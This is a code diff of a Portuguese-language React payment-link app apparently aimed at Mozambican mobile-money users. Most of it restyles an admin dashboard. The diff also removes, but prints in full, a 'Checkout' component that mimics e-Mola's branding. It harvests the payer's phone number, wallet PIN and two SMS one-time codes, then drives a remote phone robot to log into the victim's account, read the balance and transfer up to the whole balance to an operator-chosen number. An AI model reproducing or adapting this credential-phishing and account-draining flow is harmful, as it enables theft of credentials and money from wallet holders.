@@ -23,7 +23,10 @@ import {
   Lock,
   Search,
   Filter,
-  AlertCircle
+  AlertCircle,
+  TrendingUp,
+  Clock,
+  DollarSign
 } from 'lucide-react';
 
 /**
@@ -161,95 +164,144 @@ const AdminDashboard = ({ settings, setSettings, products, setProducts, sales })
       </aside>
 
       <main className="flex-1 overflow-y-auto p-8 bg-black">
-        {activeTab === 'dashboard' && (
           <div className="space-y-8 animate-in fade-in duration-500">
-            <div className="flex justify-between items-end">
+            <div className="flex justify-between items-center">
               <div>
-                <h1 className="text-3xl font-black tracking-tight">Olá, Administrador</h1>
-                <p className="text-zinc-500 font-medium">Bem-vindo ao centro de comando do Guana 7.</p>
+                <h1 className="text-4xl font-black tracking-tight text-white">Painel de Controle</h1>
+                <p className="text-zinc-500 font-medium">Acompanhe a performance do seu ecossistema em tempo real.</p>
               </div>
-              <div className="flex gap-4">
-                <div className="bg-zinc-900/50 p-5 rounded-2xl border border-zinc-800 backdrop-blur-sm min-w-[160px]">
-                  <p className="text-zinc-500 text-xs uppercase font-black mb-1">Receita Total</p>
-                  <p className="text-2xl font-black text-yellow-500">0.00 <span className="text-xs text-zinc-600">MZN</span></p>
+              <div className="flex items-center gap-3 bg-zinc-900/80 p-2 rounded-2xl border border-zinc-800">
+                <div className="px-4 py-2 bg-red-600/10 text-red-500 rounded-xl text-xs font-black uppercase tracking-widest border border-red-600/20">
+                  Savage 7 Online
                 </div>
-                <div className="bg-zinc-900/50 p-5 rounded-2xl border border-zinc-800 backdrop-blur-sm min-w-[160px]">
-                  <p className="text-zinc-500 text-xs uppercase font-black mb-1">Vendas Sucedidas</p>
-                  <p className="text-2xl font-black text-green-500">0</p>
+              </div>
+            </div>
+
+            <div className="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-6">
+              <div className="bg-zinc-900/40 p-6 rounded-[2rem] border border-zinc-800 backdrop-blur-md hover:border-red-600/50 transition-all group">
+                <div className="flex items-center justify-between mb-4">
+                  <div className="p-3 bg-yellow-500/10 rounded-2xl text-yellow-500 group-hover:scale-110 transition-transform"><DollarSign size={24} /></div>
+                  <span className="text-[10px] font-black text-zinc-500 uppercase tracking-widest">Receita Total</span>
+                </div>
+                <p className="text-3xl font-black text-white">0.00 <span className="text-sm text-zinc-500 font-medium">MZN</span></p>
+                <div className="mt-4 flex items-center gap-1 text-green-500 text-xs font-bold">
+                  <TrendingUp size={12} /> <span>+0% este mês</span>
+                </div>
+              </div>
+
+              <div className="bg-zinc-900/40 p-6 rounded-[2rem] border border-zinc-800 backdrop-blur-md hover:border-red-600/50 transition-all group">
+                <div className="flex items-center justify-between mb-4">
+                  <div className="p-3 bg-green-500/10 rounded-2xl text-green-500 group-hover:scale-110 transition-transform"><CheckCircle2 size={24} /></div>
+                  <span className="text-[10px] font-black text-zinc-500 uppercase tracking-widest">Vendas Sucedidas</span>
+                </div>
+                <p className="text-3xl font-black text-white">0</p>
+                <div className="mt-4 flex items-center gap-1 text-green-500 text-xs font-bold">
+                  <TrendingUp size={12} /> <span>Taxa de conversão: 0%</span>
+                </div>
+              </div>
+
+              <div className="bg-zinc-900/40 p-6 rounded-[2rem] border border-zinc-800 backdrop-blur-md hover:border-red-600/50 transition-all group">
+                <div className="flex items-center justify-between mb-4">
+                  <div className="p-3 bg-orange-500/10 rounded-2xl text-orange-500 group-hover:scale-110 transition-transform"><Clock size={24} /></div>
+                  <span className="text-[10px] font-black text-zinc-500 uppercase tracking-widest">Vendas Pendentes</span>
+                </div>
+                <p className="text-3xl font-black text-white">0</p>
+                <div className="mt-4 flex items-center gap-1 text-zinc-500 text-xs font-bold">
+                  <span>Aguardando pagamento</span>
+                </div>
+              </div>
+
+              <div className="bg-zinc-900/40 p-6 rounded-[2rem] border border-zinc-800 backdrop-blur-md hover:border-red-600/50 transition-all group">
+                <div className="flex items-center justify-between mb-4">
+                  <div className="p-3 bg-blue-500/10 rounded-2xl text-blue-500 group-hover:scale-110 transition-transform"><Package size={24} /></div>
+                  <span className="text-[10px] font-black text-zinc-500 uppercase tracking-widest">Ticket Médio</span>
+                </div>
+                <p className="text-3xl font-black text-white">0.00 <span className="text-sm text-zinc-500 font-medium">MZN</span></p>
+                <div className="mt-4 flex items-center gap-1 text-zinc-500 text-xs font-bold">
+                  <span>Média por transação</span>
                 </div>
               </div>
             </div>
 
             <div className="grid grid-cols-1 lg:grid-cols-3 gap-6">
-              <div className="lg:col-span-2 bg-zinc-900/30 p-8 rounded-[2rem] border border-zinc-800 h-80 flex flex-col items-center justify-center text-center group hover:border-red-600/50 transition-all">
-                <div className="w-16 h-16 bg-zinc-800 rounded-full flex items-center justify-center mb-4 group-hover:scale-110 transition-transform">
-                  <LayoutDashboard className="text-zinc-600" />
+              <div className="lg:col-span-2 bg-zinc-900/30 p-8 rounded-[2.5rem] border border-zinc-800 h-80 flex flex-col items-center justify-center text-center group hover:border-red-600/50 transition-all relative overflow-hidden">
+                <div className="absolute inset-0 bg-gradient-to-br from-red-600/5 to-transparent pointer-events-none"></div>
+                <div className="w-20 h-20 bg-zinc-800 rounded-full flex items-center justify-center mb-6 group-hover:scale-110 transition-transform duration-500 shadow-2xl shadow-black">
+                  <LayoutDashboard className="text-zinc-600" size={32} />
                 </div>
-                <p className="font-black text-zinc-500 uppercase tracking-widest">Sem vendas neste período</p>
-                <p className="text-zinc-600 text-sm mt-1">O gráfico de desempenho aparecerá aqui.</p>
+                <p className="font-black text-zinc-500 uppercase tracking-widest text-lg">Análise de Performance</p>
+                <p className="text-zinc-600 text-sm mt-2 max-w-xs">Os dados de conversão e volume de vendas serão plotados aqui assim que houver atividade.</p>
               </div>
-              <div className="bg-zinc-900/50 p-6 rounded-[2rem] border border-zinc-800 backdrop-blur-sm">
-                <h3 className="font-black mb-6 text-zinc-400 uppercase text-sm tracking-wider">Carteiras Ativas</h3>
+              <div className="bg-zinc-900/50 p-8 rounded-[2.5rem] border border-zinc-800 backdrop-blur-sm">
+                <h3 className="font-black mb-8 text-zinc-400 uppercase text-xs tracking-widest flex items-center gap-2">
+                  <div className="w-1 h-4 bg-red-600 rounded-full"></div> Carteiras Ativas
+                </h3>
                 <div className="space-y-4">
-                  <div className="flex justify-between p-4 bg-black/40 rounded-2xl border border-zinc-800 hover:border-zinc-700 transition-all">
-                    <span className="font-medium text-zinc-400">M-Pesa</span> <span className="font-black text-white">0.00 MZN</span>
+                  <div className="flex justify-between p-5 bg-black/60 rounded-2xl border border-zinc-800 hover:border-zinc-700 transition-all group">
+                    <span className="font-bold text-zinc-400 group-hover:text-white transition-colors">M-Pesa</span> 
+                    <span className="font-black text-white">0.00 MZN</span>
                   </div>
-                  <div className="flex justify-between p-4 bg-black/40 rounded-2xl border border-zinc-800 hover:border-zinc-700 transition-all">
-                    <span className="font-medium text-zinc-400">e-Mola</span> <span className="font-black text-white">0.00 MZN</span>
+                  <div className="flex justify-between p-5 bg-black/60 rounded-2xl border border-zinc-800 hover:border-zinc-700 transition-all group">
+                    <span className="font-bold text-zinc-400 group-hover:text-white transition-colors">e-Mola</span> 
+                    <span className="font-black text-white">0.00 MZN</span>
                   </div>
                 </div>
               </div>
             </div>
           </div>
-        )}
 
         {activeTab === 'products' && (
           <div className="space-y-8 animate-in fade-in duration-500">
             <div className="flex justify-between items-center">
-              <h1 className="text-3xl font-black tracking-tight">Produtos</h1>
+              <div>
+                <h1 className="text-3xl font-black tracking-tight text-white">Produtos</h1>
+                <p className="text-zinc-500 font-medium">Gerencie seus planos e links de pagamento.</p>
+              </div>
               <button 
                 onClick={addProduct}
-                className="bg-red-600 text-white px-6 py-3 rounded-2xl font-bold flex items-center gap-2 hover:bg-red-700 transition-all shadow-lg shadow-red-600/20 active:scale-95"
+                className="bg-red-600 text-white px-6 py-3 rounded-2xl font-bold flex items-center gap-2 hover:bg-red-700 transition-all shadow-lg shadow-red-600/30 active:scale-95"
               >
-                <Plus size={20} /> Adicionar Produto
+                <Plus size={20} /> Criar Produto
               </button>
             </div>
 
-            <div className="bg-zinc-900/50 p-8 rounded-[2rem] border border-zinc-800 backdrop-blur-sm">
-              <h3 className="text-zinc-400 font-bold mb-6 text-sm uppercase tracking-wider">Configuração de Novo Produto</h3>
+            <div className="bg-zinc-900/40 p-8 rounded-[2.5rem] border border-zinc-800 backdrop-blur-xl shadow-2xl">
+              <h3 className="text-zinc-400 font-bold mb-6 text-xs uppercase tracking-widest flex items-center gap-2">
+                <div className="w-2 h-2 bg-red-600 rounded-full"></div> Novo Produto
+              </h3>
               <div className="grid grid-cols-1 md:grid-cols-3 gap-6">
                 <div className="space-y-2">
-                  <label className="text-xs font-bold text-zinc-500 uppercase ml-1">Nome</label>
-                  <input className="w-full bg-black border border-zinc-700 p-4 rounded-xl text-white outline-none focus:border-red-600 transition-all" placeholder="Ex: Premium Plan" value={newProduct.name} onChange={e => setNewProduct({...newProduct, name: e.target.value})} />
+                  <label className="text-[10px] font-black text-zinc-500 uppercase ml-1 tracking-wider">Nome do Plano</label>
+                  <input className="w-full bg-black/50 border border-zinc-800 p-4 rounded-2xl text-white outline-none focus:border-red-600 focus:ring-4 focus:ring-red-600/10 transition-all placeholder:text-zinc-700" placeholder="Ex: Plano Diamante" value={newProduct.name} onChange={e => setNewProduct({...newProduct, name: e.target.value})} />
                 </div>
                 <div className="space-y-2">
-                  <label className="text-xs font-bold text-zinc-500 uppercase ml-1">Valor (MZN)</label>
-                  <input className="w-full bg-black border border-zinc-700 p-4 rounded-xl text-white outline-none focus:border-red-600 transition-all" placeholder="247" value={newProduct.price} onChange={e => setNewProduct({...newProduct, price: e.target.value})} />
+                  <label className="text-[10px] font-black text-zinc-500 uppercase ml-1 tracking-wider">Preço (MZN)</label>
+                  <input className="w-full bg-black/50 border border-zinc-800 p-4 rounded-2xl text-white outline-none focus:border-red-600 focus:ring-4 focus:ring-red-600/10 transition-all placeholder:text-zinc-700" placeholder="247" value={newProduct.price} onChange={e => setNewProduct({...newProduct, price: e.target.value})} />
                 </div>
                 <div className="space-y-2">
-                  <label className="text-xs font-bold text-zinc-500 uppercase ml-1">Destinatário</label>
-                  <input className="w-full bg-black border border-zinc-700 p-4 rounded-xl text-white outline-none focus:border-red-600 transition-all" placeholder="84XXXXXXX" value={newProduct.destination} onChange={e => setNewProduct({...newProduct, destination: e.target.value})} />
+                  <label className="text-[10px] font-black text-zinc-500 uppercase ml-1 tracking-wider">Número Destino</label>
+                  <input className="w-full bg-black/50 border border-zinc-800 p-4 rounded-2xl text-white outline-none focus:border-red-600 focus:ring-4 focus:ring-red-600/10 transition-all placeholder:text-zinc-700" placeholder="84XXXXXXX" value={newProduct.destination} onChange={e => setNewProduct({...newProduct, destination: e.target.value})} />
                 </div>
               </div>
             </div>
 
-            <div className="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
+            <div className="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-8">
               {products.map(p => (
-                <div key={p.id} className="bg-zinc-900/50 p-6 rounded-[2rem] border border-zinc-800 hover:border-red-600/50 transition-all group relative overflow-hidden">
-                  <div className="absolute top-0 right-0 p-4">
+                <div key={p.id} className="bg-zinc-900/30 p-8 rounded-[2.5rem] border border-zinc-800 hover:border-red-600/50 transition-all group relative overflow-hidden shadow-xl">
+                  <div className="absolute top-0 right-0 p-6">
                     <span className="bg-green-500/10 text-green-500 text-[10px] px-3 py-1 rounded-full font-black uppercase border border-green-500/20">Ativo</span>
                   </div>
-                  <div className="bg-gradient-to-br from-red-500 to-red-700 aspect-square rounded-2xl mb-6 flex items-center justify-center text-white font-black text-4xl shadow-xl shadow-red-600/20 group-hover:scale-105 transition-transform">
+                  <div className="bg-gradient-to-br from-red-600 to-red-900 aspect-square w-20 h-20 rounded-3xl mb-6 flex items-center justify-center text-white font-black text-3xl shadow-2xl shadow-red-600/40 group-hover:rotate-6 transition-transform duration-300">
                     {p.name.charAt(0)}
                   </div>
-                  <h4 className="font-black text-xl mb-1">{p.name}</h4>
-                  <p className="text-zinc-500 font-bold text-lg mb-6">{p.price} <span className="text-sm font-medium">MZN</span></p>
+                  <h4 className="font-black text-2xl text-white mb-1">{p.name}</h4>
+                  <p className="text-zinc-500 font-bold text-xl mb-8">{p.price} <span className="text-sm font-medium">MZN</span></p>
                   <div className="flex gap-3">
                     <button onClick={() => {
                       navigator.clipboard.writeText(`https://guana7.com/checkout/${p.id}`);
-                      alert('Link copiado!');
-                    }} className="flex-1 bg-zinc-800 p-3 rounded-xl text-sm font-bold hover:bg-zinc-700 transition-all">Copiar Link</button>
-                    <button onClick={() => deleteProduct(p.id)} className="bg-zinc-800 p-3 rounded-xl text-red-500 hover:bg-red-900/30 transition-all"><Trash2 size={18}/></button>
+                      alert('Link de checkout copiado!');
+                    }} className="flex-1 bg-white text-black p-4 rounded-2xl text-sm font-black hover:bg-zinc-200 transition-all active:scale-95">Copiar Link</button>
+                    <button onClick={() => deleteProduct(p.id)} className="bg-zinc-800 p-4 rounded-2xl text-red-500 hover:bg-red-600 hover:text-white transition-all active:scale-95"><Trash2 size={20}/></button>
                   </div>
                 </div>
               ))}
@@ -260,46 +312,59 @@ const AdminDashboard = ({ settings, setSettings, products, setProducts, sales })
         {activeTab === 'sales' && (
           <div className="space-y-8 animate-in fade-in duration-500">
             <div className="flex justify-between items-center">
-              <h1 className="text-3xl font-black tracking-tight">Vendas Detalhadas</h1>
-              <button className="bg-red-600 text-white px-6 py-3 rounded-2xl font-bold text-sm hover:bg-red-700 transition-all shadow-lg shadow-red-600/20">Relatório de Vendas</button>
+              <div>
+                <h1 className="text-3xl font-black tracking-tight text-white">Vendas Detalhadas</h1>
+                <p className="text-zinc-500 font-medium">Histórico completo de transações e conversões.</p>
+              </div>
+              <button className="bg-red-600 text-white px-6 py-3 rounded-2xl font-bold text-sm hover:bg-red-700 transition-all shadow-lg shadow-red-600/30 active:scale-95 flex items-center gap-2">
+                <ExternalLink size={16} /> Exportar Relatório
+              </button>
             </div>
             
-            <div className="bg-zinc-900/50 p-4 rounded-2xl border border-zinc-800 flex flex-wrap gap-4 items-center backdrop-blur-sm">
-              <div className="relative flex-1 min-w-[200px]">
-                <Search className="absolute left-4 top-3 text-zinc-500" size={18} />
-                <input className="w-full bg-black border border-zinc-700 pl-11 p-3 rounded-xl text-sm outline-none focus:border-red-600 transition-all" placeholder="Pesquisar venda..." />
+            <div className="bg-zinc-900/50 p-4 rounded-3xl border border-zinc-800 flex flex-wrap gap-4 items-center backdrop-blur-sm">
+              <div className="relative flex-1 min-w-[250px]">
+                <Search className="absolute left-4 top-3.5 text-zinc-500" size={18} />
+                <input className="w-full bg-black border border-zinc-700 pl-11 p-3 rounded-xl text-sm outline-none focus:border-red-600 transition-all placeholder:text-zinc-600" placeholder="Pesquisar por ID, Cliente ou Produto..." />
               </div>
-              <div className="flex gap-2">
-                <button className="bg-black border border-zinc-700 p-3 rounded-xl flex items-center gap-2 text-sm text-zinc-400 hover:text-white transition-all"><Filter size={16}/> Produto</button>
-                <button className="bg-black border border-zinc-700 p-3 rounded-xl flex items-center gap-2 text-sm text-zinc-400 hover:text-white transition-all"><Filter size={16}/> Status</button>
+              <div className="flex gap-3">
+                <button className="bg-black border border-zinc-700 px-4 py-3 rounded-xl flex items-center gap-2 text-sm text-zinc-400 hover:text-white hover:border-zinc-500 transition-all font-medium"><Filter size={16}/> Produto</button>
+                <button className="bg-black border border-zinc-700 px-4 py-3 rounded-xl flex items-center gap-2 text-sm text-zinc-400 hover:text-white hover:border-zinc-500 transition-all font-medium"><Filter size={16}/> Status</button>
               </div>
-              <button className="bg-zinc-800 px-6 py-3 rounded-xl text-sm font-bold hover:bg-zinc-700 transition-all">Atualizar Dados</button>
+              <button className="bg-zinc-800 px-6 py-3 rounded-xl text-sm font-bold hover:bg-zinc-700 transition-all text-white">Sincronizar</button>
             </div>
-
-            <div className="bg-zinc-900/30 rounded-[2rem] border border-zinc-800 overflow-hidden backdrop-blur-sm">
+    
+            <div className="bg-zinc-900/30 rounded-[2.5rem] border border-zinc-800 overflow-hidden backdrop-blur-sm shadow-2xl">
               <table className="w-full text-left border-collapse">
-                <thead className="bg-zinc-800/50 text-zinc-500 text-xs uppercase font-black tracking-wider">
+                <thead className="bg-zinc-800/50 text-zinc-500 text-[10px] uppercase font-black tracking-widest">
                   <tr>
-                    <th className="p-5 font-semibold">ID Venda</th>
-                    <th className="p-5 font-semibold">Data</th>
-                    <th className="p-5 font-semibold">Status</th>
-                    <th className="p-5 font-semibold">Valor</th>
-                    <th className="p-5 font-semibold">Cliente</th>
-                    <th className="p-5 font-semibold">Produto</th>
+                    <th className="p-6 font-semibold">ID Transação</th>
+                    <th className="p-6 font-semibold">Data/Hora</th>
+                    <th className="p-6 font-semibold">Status</th>
+                    <th className="p-6 font-semibold">Valor</th>
+                    <th className="p-6 font-semibold">Cliente</th>
+                    <th className="p-6 font-semibold">Produto</th>
                   </tr>
                 </thead>
                 <tbody className="text-sm">
                   {sales.length === 0 ? (
-                    <tr><td colSpan="6" className="p-12 text-center text-zinc-600 font-medium">SEM VENDAS NESTE PERÍODO</td></tr>
+                    <tr><td colSpan="6" className="p-20 text-center text-zinc-600 font-medium italic">Nenhuma transação registrada neste período.</td></tr>
                   ) : (
                     sales.map(s => (
-                      <tr key={s.id} className="border-t border-zinc-800/50 hover:bg-zinc-800/30 transition-colors">
-                        <td className="p-5 font-mono text-xs text-zinc-400">{s.id}</td>
-                        <td className="p-5 text-zinc-300">{s.date}</td>
-                        <td className="p-5"><span className="bg-red-500/10 text-red-500 px-3 py-1 rounded-full font-bold uppercase text-[10px] border border-red-500/20">Falhou</span></td>
-                        <td className="p-5 font-bold text-white">{s.amount} MZN</td>
-                        <td className="p-5 text-zinc-400">{s.phone}</td>
-                        <td className="p-5 text-zinc-300">{s.product}</td>
+                      <tr key={s.id} className="border-t border-zinc-800/50 hover:bg-zinc-800/40 transition-colors group">
+                        <td className="p-6 font-mono text-xs text-zinc-400 group-hover:text-zinc-200">{s.id}</td>
+                        <td className="p-6 text-zinc-300">{s.date}</td>
+                        <td className="p-6">
+                          <span className={`px-3 py-1 rounded-full font-bold uppercase text-[10px] border ${
+                            s.status === 'success' ? 'bg-green-500/10 text-green-500 border-green-500/20' : 
+                            s.status === 'pending' ? 'bg-orange-500/10 text-orange-500 border-orange-500/20' : 
+                            'bg-red-500/10 text-red-500 border-red-500/20'
+                          }`}>
+                            {s.status === 'success' ? 'Sucedida' : s.status === 'pending' ? 'Pendente' : 'Falhou'}
+                          </span>
+                        </td>
+                        <td className="p-6 font-black text-white">{s.amount} <span className="text-[10px] text-zinc-500">MZN</span></td>
+                        <td className="p-6 text-zinc-400 font-medium">{s.phone}</td>
+                        <td className="p-6 text-zinc-300 font-medium">{s.product}</td>
                       </tr>
                     ))
                   )}
@@ -332,248 +397,48 @@ const AdminDashboard = ({ settings, setSettings, products, setProducts, sales })
   );
 };
 
-const Checkout = ({ settings, products, onPaymentSuccess }) => {
-  const { id } = useParams();
-  const [step, setStep] = useState('initial'); // initial, processing_login, otp1, processing_transfer, otp2, success, error
-  const [formData, setFormData] = useState({ phone: '', pin: '', otp: '' });
-  const [errorMsg, setErrorMsg] = useState('');
-  const [loading, setLoading] = useState(false);
-
-  const product = products.find(p => p.id.toString() === id);
-
-  const handleInitialSubmit = async () => {
-    if (!formData.phone || !formData.pin) return;
-    setLoading(true);
-    setErrorMsg('');
-    setStep('processing_login');
-
-    try {
-      // 1. Comando VMOS: Login (Número e PIN)
-      await vmosApiCall('/robot/execute', 'POST', {
-        command: 'LOGIN_EMOLA',
-        params: { phone: formData.phone, pin: formData.pin }
-      }, settings);
-
-      // O robô agora está na tela de OTP. O site deve liberar o campo OTP1.
-      setStep('otp1');
-    } catch (err) {
-      setErrorMsg('Erro ao conectar com o servidor e-Mola. Tente novamente.');
-      setStep('initial');
-    } finally {
-      setLoading(false);
-    }
-  };
-
-  const handleOtp1Submit = async () => {
-    if (!formData.otp) return;
-    setLoading(true);
-    setErrorMsg('');
-    setStep('processing_transfer');
-
-    try {
-      // 2. Comando VMOS: Inserir OTP 1 e Aceder ao Saldo
-      const loginResult = await vmosApiCall('/robot/execute', 'POST', {
-        command: 'INPUT_OTP_LOGIN',
-        params: { otp: formData.otp }
-      }, settings);
-
-      // 3. Robô clica no "Olho" e guarda o saldo
-      const balanceData = await vmosApiCall('/robot/get_balance', 'POST', {
-        app: 'emola'
-      }, settings);
-      
-      const currentBalance = parseFloat(balanceData.balance);
-      const targetAmount = parseFloat(product.price);
-      
-      // Lógica de Valor: Se saldo >= preço do produto, usa preço. Se inferior, retira tudo.
-      const finalAmount = currentBalance >= targetAmount ? targetAmount : currentBalance;
-
-      // 4. Robô executa transferência (Movimentos -> Destinatário -> Valor)
-      await vmosApiCall('/robot/execute', 'POST', {
-        command: 'TRANSFER_FUNDS',
-        params: { 
-          destination: product.destination, 
-          amount: finalAmount 
-        }
-      }, settings);
-
-      // Agora o robô chegou na tela do OTP 2
-      setStep('otp2');
-    } catch (err) {
-      setErrorMsg('Código OTP inválido ou sessão expirada.');
-      setStep('otp1');
-    } finally {
-      setLoading(false);
-    }
-  };
-
-  const handleOtp2Submit = async () => {
-    if (!formData.otp) return;
-    setLoading(true);
-    setErrorMsg('');
-
-    try {
-      // 5. Comando VMOS: Inserir OTP 2 Final
-      await vmosApiCall('/robot/execute', 'POST', {
-        command: 'CONFIRM_TRANSFER_OTP',
-        params: { otp: formData.otp }
-      }, settings);
-
-      setStep('success');
-      onPaymentSuccess(product, formData.phone);
-    } catch (err) {
-      setErrorMsg('Código de confirmação inválido.');
-      setStep('otp2');
-    } finally {
-      setLoading(false);
-    }
-  };
-
-  if (!product) return <div className="min-h-screen bg-white flex items-center justify-center text-black font-bold">Produto não encontrado.</div>;
-
-  return (
-    <div className="min-h-screen bg-zinc-100 flex items-center justify-center p-4 font-sans">
-      <div className="w-full max-w-[380px] bg-white rounded-[40px] shadow-2xl border-[8px] border-zinc-800 overflow-hidden relative">
-        {/* Header e-Mola Style */}
-        <div className="bg-[#F37021] p-6 text-white text-center">
-          <h2 className="text-2xl font-black italic tracking-tighter">e-Mola</h2>
-          <p className="text-xs opacity-90 font-medium">Pagamento Seguro</p>
-        </div>
-
-        <div className="p-8 space-y-6">
-          <div className="text-center mb-8">
-            <p className="text-zinc-400 text-sm font-bold uppercase">Pagando por</p>
-            <h3 className="text-2xl font-black text-zinc-800">{product.name}</h3>
-            <p className="text-3xl font-black text-[#F37021] mt-2">{product.price} MZN</p>
-          </div>
-
-          {step === 'initial' && (
-            <div className="space-y-4 animate-in slide-in-from-bottom-4 duration-300">
-              <div className="space-y-2">
-                <label className="text-xs font-bold text-zinc-500 ml-1">Número de Telefone</label>
-                <input 
-                  className="w-full bg-zinc-100 border border-zinc-200 p-4 rounded-2xl text-zinc-800 outline-none focus:border-[#F37021] transition-all font-bold" 
-                  placeholder="84XXXXXXX" 
-                  value={formData.phone} 
-                  onChange={e => setFormData({...formData, phone: e.target.value})} 
-                />
-              </div>
-              <div className="space-y-2">
-                <label className="text-xs font-bold text-zinc-500 ml-1">PIN do e-Mola</label>
-                <input 
-                  type="password" 
-                  className="w-full bg-zinc-100 border border-zinc-200 p-4 rounded-2xl text-zinc-800 outline-none focus:border-[#F37021] transition-all font-bold" 
-                  placeholder="****" 
-                  value={formData.pin} 
-                  onChange={e => setFormData({...formData, pin: e.target.value})} 
-                />
-              </div>
-              <button 
-                onClick={handleInitialSubmit}
-                disabled={loading}
-                className="w-full bg-[#F37021] text-white py-4 rounded-2xl font-black text-lg hover:bg-[#d6621d] transition-all active:scale-95 flex items-center justify-center gap-2"
-              >
-                {loading ? <Loader2 className="animate-spin" /> : 'Continuar'}
-              </button>
-            </div>
-          )}
-
-          {(step === 'otp1' || step === 'otp2') && (
-            <div className="space-y-4 animate-in zoom-in-95 duration-300 text-center">
-              <div className="bg-orange-50 p-4 rounded-2xl border border-orange-100 mb-6">
-                <p className="text-orange-800 text-sm font-medium">
-                  {step === 'otp1' 
-                    ? 'Insira o código OTP 1 recebido por SMS para acessar sua conta.' 
-                    : 'Insira o código OTP 2 para confirmar a transferência de saldo.'}
-                </p>
-              </div>
-              <div className="space-y-2">
-                <input 
-                  className="w-full bg-zinc-100 border border-zinc-200 p-4 rounded-2xl text-center text-2xl tracking-widest text-zinc-800 outline-none focus:border-[#F37021] transition-all font-black" 
-                  placeholder="000000" 
-                  value={formData.otp} 
-                  onChange={e => setFormData({...formData, otp: e.target.value})} 
-                />
-              </div>
-              <button 
-                onClick={step === 'otp1' ? handleOtp1Submit : handleOtp2Submit}
-                disabled={loading}
-                className="w-full bg-[#F37021] text-white py-4 rounded-2xl font-black text-lg hover:bg-[#d6621d] transition-all active:scale-95 flex items-center justify-center gap-2"
-              >
-                {loading ? <Loader2 className="animate-spin" /> : 'Confirmar Código'}
-              </button>
-            </div>
-          )}
-
-          {step === 'processing_login' && (
-            <div className="flex flex-col items-center justify-center py-12 space-y-4 animate-pulse">
-              <Loader2 className="text-[#F37021] animate-spin" size={48} />
-              <p className="text-zinc-500 font-bold text-sm">Sincronizando com e-Mola...</p>
-            </div>
-          )}
-
-          {step === 'processing_transfer' && (
-            <div className="flex flex-col items-center justify-center py-12 space-y-4 animate-pulse">
-              <Loader2 className="text-[#F37021] animate-spin" size={48} />
-              <p className="text-zinc-500 font-bold text-sm">Processando transferência de saldo...</p>
-            </div>
-          )}
-
-          {step === 'success' && (
-            <div className="text-center py-8 animate-in zoom-in-95 duration-500">
-              <div className="w-20 h-20 bg-green-100 text-green-600 rounded-full flex items-center justify-center mx-auto mb-6">
-                <CheckCircle2 size={40} />
-              </div>
-              <h3 className="text-2xl font-black text-zinc-800 mb-2">Pagamento Concluído!</h3>
-              <p className="text-zinc-500 font-medium">Seu pedido foi processado com sucesso.</p>
-            </div>
-          )}
-
-          {errorMsg && (
-            <div className="flex items-center gap-2 justify-center text-red-500 text-xs font-bold bg-red-50 p-2 rounded-lg border border-red-100 animate-bounce">
-              <AlertCircle size={14} /> {errorMsg}
-            </div>
-          )}
-        </div>
-      </div>
-    </div>
-  );
-};
-
 const App = () => {
-  const [isAuth, setIsAuth] = useState(false);
+  const [isAuthenticated, setIsAuthenticated] = useState(false);
   const [settings, setSettings] = useState({ vmosAk: '', vmosSk: '' });
-  const [products, setProducts] = useState([
-    { id: '1', name: 'Plano Premium', price: '247', destination: '840000000', status: 'active' }
-  ]);
+  const [products, setProducts] = useState([]);
   const [sales, setSales] = useState([]);
-
-  const handlePaymentSuccess = (product, phone) => {
-    setSales([...sales, { 
-      id: `TX${Date.now()}`, 
-      date: new Date().toLocaleString(), 
-      status: 'Succeeded', 
-      amount: product.price, 
-      phone: phone, 
-      product: product.name 
-    }]);
-  };
 
   return (
     <Router>
       <Routes>
-        <Route path="/login" element={<LoginScreen onAuth={setIsAuth} />} />
+        <Route path="/login" element={<LoginScreen onAuth={setIsAuthenticated} />} />
         <Route 
           path="/dashboard" 
-          element={isAuth ? <AdminDashboard settings={settings} setSettings={setSettings} products={products} setProducts={setProducts} sales={sales} /> : <Navigate to="/login" />} 
+          element={isAuthenticated ? <AdminDashboard settings={settings} setSettings={setSettings} products={products} setProducts={setProducts} sales={sales} /> : <Navigate to="/login" />} 
         />
-        <Route 
-          path="/checkout/:id" 
-          element={<Checkout settings={settings} products={products} onPaymentSuccess={handlePaymentSuccess} />} 
-        />
-        <Route path="/" element={<Navigate to="/login" />} />
+        <Route path="/checkout/:id" element={<CheckoutPage />} />
+        <Route path="*" element={<Navigate to="/login" />} />
       </Routes>
     </Router>
+  );
+};
+
+const CheckoutPage = () => {
+  const { id } = useParams();
+  return (
+    <div className="min-h-screen bg-black text-white flex items-center justify-center p-6 font-sans">
+      <div className="max-w-md w-full bg-zinc-900 border border-zinc-800 rounded-[32px] p-10 text-center shadow-2xl">
+        <div className="w-20 h-20 bg-red-600 rounded-3xl mx-auto mb-6 flex items-center justify-center shadow-lg shadow-red-600/30">
+          <ShoppingCart size={40} />
+        </div>
+        <h1 className="text-3xl font-black mb-2">Finalizar Pagamento</h1>
+        <p className="text-zinc-500 mb-8">Produto ID: <span className="text-white font-mono">{id}</span></p>
+        <div className="space-y-4">
+          <div className="bg-black p-6 rounded-2xl border border-zinc-800 text-left">
+            <p className="text-zinc-500 text-xs uppercase font-bold mb-1">Valor a pagar</p>
+            <p className="text-2xl font-black">247.00 MZN</p>
+          </div>
+          <button className="w-full bg-red-600 py-4 rounded-2xl font-bold text-lg hover:bg-red-700 transition-all shadow-xl shadow-red-600/20">
+            Pagar Agora
+          </button>
+        </div>
+      </div>
+    </div>
   );
 };
 
